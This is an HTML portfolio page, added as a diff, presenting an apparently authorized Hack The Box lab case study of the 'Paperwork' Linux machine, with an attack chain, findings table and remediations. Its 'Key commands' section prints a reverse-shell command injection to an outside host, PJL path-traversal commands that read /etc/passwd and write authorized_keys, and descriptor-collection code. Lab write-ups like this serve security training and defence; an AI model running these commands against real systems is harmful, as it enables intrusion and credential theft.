@@ -1,0 +1,126 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="Paperwork (Hack The Box, Linux) case study: LPD job-name command injection on a legacy print gateway, a JetDirect/PJL path traversal used to write an SSH key, and a root management socket that leaks a privileged file descriptor over SCM_RIGHTS.">
+  <title>Paperwork case study | ktito254</title>
+  <link rel="stylesheet" href="../assets/css/styles.css">
+  <script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap nav">
+      <a class="brand" href="../index.html" aria-label="Portfolio home">
+        <span>ktito254<span class="accent">//</span>lab</span>
+      </a>
+      <button class="nav-toggle" type="button" aria-label="Open navigation" aria-controls="nav-links">Menu</button>
+      <ul class="nav-links" id="nav-links">
+        <li><a href="../index.html">Home</a></li>
+        <li><a href="paperwork.html" aria-current="page">Case studies</a></li>
+        <li><a href="../index.html#approach">Approach</a></li>
+      </ul>
+    </div>
+  </header>
+  <main id="main">
+    <section class="hero">
+      <div class="wrap">
+        <p class="breadcrumb"><a href="../index.html">Home</a> / Case studies / Paperwork</p>
+        <p class="eyebrow">Hack The Box, authorized lab engagement</p>
+        <h1>Paperwork <span class="glow">/ Linux</span></h1>
+        <p class="lede">An intake portal accepted print jobs over an unauthenticated legacy protocol and copied the job name from the control file into a shell command. The internal printer service allowed path traversal for read and write, which was enough to plant an SSH key for the account that owned it. Root came from a management socket that answered a security event by handing an unprivileged client an open, privileged file descriptor containing an administrator password the root account also accepted.</p>
+        <div class="btn-row">
+          <a class="btn btn-primary" href="../docs/paperwork-writeup.md">Technical writeup</a>
+          <a class="btn btn-secondary" href="../docs/paperwork-poc.py">Proof of concept</a>
+          <a class="btn btn-secondary" href="../docs/paperwork-assessment-report.md">Stakeholder report</a>
+        </div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">01 / Result</p>
+          <h2>What was achieved</h2>
+        </div>
+        <div class="grid grid-3">
+          <article class="card"><h3>Print gateway RCE</h3><p>The portal published the processor source, which showed the LPD job name being interpolated into a shell command. A quote in the control file ran a command as the print service account.</p><span class="tag hot">unauthenticated</span></article>
+          <article class="card"><h3>Traversal to a shell</h3><p>The loopback JetDirect service read and wrote files relative to its spool. Three levels of traversal reached a writable authorized_keys, and the account's key gave interactive access and the user flag.</p><span class="tag good">user</span></article>
+          <article class="card"><h3>Descriptor disclosure</h3><p>A root management socket responded to an induced security violation by sending open file descriptors over SCM_RIGHTS. One contained an administrator password that the root account reused.</p><span class="tag hot">root</span></article>
+        </div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">02 / Attack chain</p>
+          <h2>How the box fell</h2>
+          <p>Public writeups supplied the route. Every step was re-executed and verified against the assigned lab host.</p>
+        </div>
+        <ol class="steps">
+          <li class="step"><strong>Read what the portal gives you</strong><span>The page names the protocol (RFC 1179), the queue (archive_intake) and links the processor source. That download is the exploit, in about forty lines of Python.</span></li>
+          <li class="step"><strong>Find the interpolation</strong><span>The handler takes the job name from the J line of the control file and builds an echo command with shell=True. The daemon runs as lp, so the job name is code.</span></li>
+          <li class="step"><strong>Respect the framing</strong><span>The server reads the header with one recv and then exactly the announced size. Sending header and body together consumes the body and nothing runs, silently. The exploit has to pace the writes.</span></li>
+          <li class="step"><strong>Enumerate from inside</strong><span>The outside saw three ports. From lp, ss shows the print daemon, a JetDirect service on loopback, DNS stubs, and a management socket owned by root and group readable by a second account.</span></li>
+          <li class="step"><strong>Use PJL to cross the account boundary</strong><span>JetDirect reads and writes relative to its spool with traversal, at a depth specific to the host. Writing authorized_keys for the account that runs the service turns the pivot into SSH access.</span></li>
+          <li class="step"><strong>Trigger the daemon</strong><span>The management socket only speaks after an event. A PJL read outside the spool raises a security violation, and the daemon attaches two open descriptors to its reply.</span></li>
+          <li class="step"><strong>Read with the sender's privilege</strong><span>One descriptor is the service log, the other a short configuration file with an administrator password. The password is reused for root, and root SSH login is enabled with it.</span></li>
+        </ol>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">03 / Findings</p>
+          <h2>Weaknesses and fixes</h2>
+        </div>
+        <div class="table-wrap">
+        <table>
+          <thead><tr><th>Finding</th><th>Severity</th><th>Remediation</th></tr></thead>
+          <tbody>
+            <tr><td>LPD job name interpolated into a shell command</td><td class="sev critical">Critical</td><td>Pass arguments as a list and validate the field against a strict pattern.</td></tr>
+            <tr><td>Unauthenticated legacy print protocol on a public interface</td><td class="sev high">High</td><td>Restrict LPD to trusted hosts or replace it with an authenticated submission API.</td></tr>
+            <tr><td>Portal publishes the processor source</td><td class="sev medium">Medium</td><td>Serve build artefacts from an internal repository rather than the public web root.</td></tr>
+            <tr><td>JetDirect/PJL allows path traversal for read and write</td><td class="sev critical">Critical</td><td>Reject traversal, jail paths to the spool, and disable file upload outside maintenance.</td></tr>
+            <tr><td>Printer service runs as an account with SSH trust material</td><td class="sev high">High</td><td>Run it as a locked service account with no home directory or writable .ssh.</td></tr>
+            <tr><td>Root daemon sends privileged descriptors over SCM_RIGHTS</td><td class="sev critical">Critical</td><td>Never pass descriptors across a trust boundary; send allowlisted data or authenticate the socket.</td></tr>
+            <tr><td>Administrator password reused for the root account</td><td class="sev critical">Critical</td><td>Unique credentials per account, with no reuse between configuration and logins.</td></tr>
+            <tr><td>Root SSH login enabled with a password</td><td class="sev high">High</td><td>Disable password and root login, or restrict root to keys from a management address.</td></tr>
+          </tbody>
+        </table>
+        </div>
+        <div class="callout"><p>Defensive lesson: the first and last steps are the same mistake at different layers. A privileged operation accepted attacker-controlled input without validation, once as a shell string and once as an open file descriptor.</p></div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">04 / Evidence</p>
+          <h2>Key commands</h2>
+        </div>
+        <pre><code># LPD receive-job with a quote breakout in the job name
+python3 lpd_rce.py 10.10.10.10 1515 archive_intake "bash -c 'bash -i &gt;&amp; /dev/tcp/10.10.14.2/4444 0&gt;&amp;1'"
+
+# the framing that makes or breaks it: header alone, then the control body
+sock.sendall(b"\x02" + f"{len(body)} cfA001paperwork\n".encode()); time.sleep(0.4)
+sock.sendall(body)
+
+# from lp: what the outside could not see
+ss -tlnp    # 1515 LPD, 127.0.0.1:9100 JetDirect, /run/paperwork/mgmt.sock
+
+# PJL traversal: three levels on this host, NAME before SIZE for writes
+@PJL FSUPLOAD   NAME="../../../etc/passwd" OFFSET=0 SIZE=999999
+@PJL FSDOWNLOAD NAME="../../../home/archivist/.ssh/authorized_keys" SIZE=93
+
+# trigger a violation, then collect the descriptors the root daemon attaches
+@PJL FSUPLOAD NAME="../../../root/root.txt" OFFSET=0 SIZE=999999
+s.connect("/run/paperwork/mgmt.sock")
+msg, ancdata, _, _ = s.recvmsg(4096, socket.CMSG_SPACE(4))
+# -> ALERT: SECURITY_VIOLATION. FORENSIC_CONTEXT_ATTACHED.  + fds [4, 5]</code></pre>
+        <p class="lede" style="margin-top:1.5rem">Full detail is in the <a href="../docs/paperwork-writeup.md">technical writeup</a> and <a href="../docs/paperwork-poc.py">PoC</a>.</p>
+      </div>
+    </section>
+  </main>
+  <footer class="site-footer"><div class="wrap"><span>Paperwork case study, ktito254</span><span>Authorized lab work only</span></div></footer>
+</body>
+</html>
